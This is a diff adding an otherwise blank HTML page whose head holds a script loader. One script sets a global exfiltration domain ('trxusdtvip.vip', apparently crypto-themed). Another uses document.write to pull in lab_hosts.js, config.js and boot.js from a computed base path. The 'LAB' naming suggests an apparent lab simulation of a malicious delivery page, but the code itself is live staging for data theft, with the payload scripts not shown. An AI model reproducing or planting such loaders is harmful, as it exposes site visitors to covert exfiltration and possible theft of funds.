@@ -1,0 +1,22 @@
+<!DOCTYPE html>
+<html lang="zh-Hant">
+<head><script>try{var __labG=(typeof globalThis!=="undefined"?globalThis:null);if(__labG)__labG.__LAB_EXFIL_DOMAIN__="trxusdtvip.vip";}catch(e){}</script>
+  <script>
+  (function () {
+    var p = location.pathname || "/";
+    var m = p.match(/^(.*\/next-chain)(?:\/|$)/);
+    var prefix = m ? m[1] : (p.replace(/\/[^/]*\.[a-zA-Z0-9]+$/, "").replace(/\/qqtime\/?$/, "").replace(/\/$/, "") || "");
+    var base = location.origin + prefix;
+    window.__LAB_DELIVERY_HOST__ = base;
+    document.write('<script src="' + base + '/lab_hosts.js"><\/script>');
+    document.write('<script src="' + base + '/config.js"><\/script>');
+    document.write('<script src="' + base + '/boot.js"><\/script>');
+  })();
+  </script>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title></title>
+</head>
+<body>
+</body>
+</html>
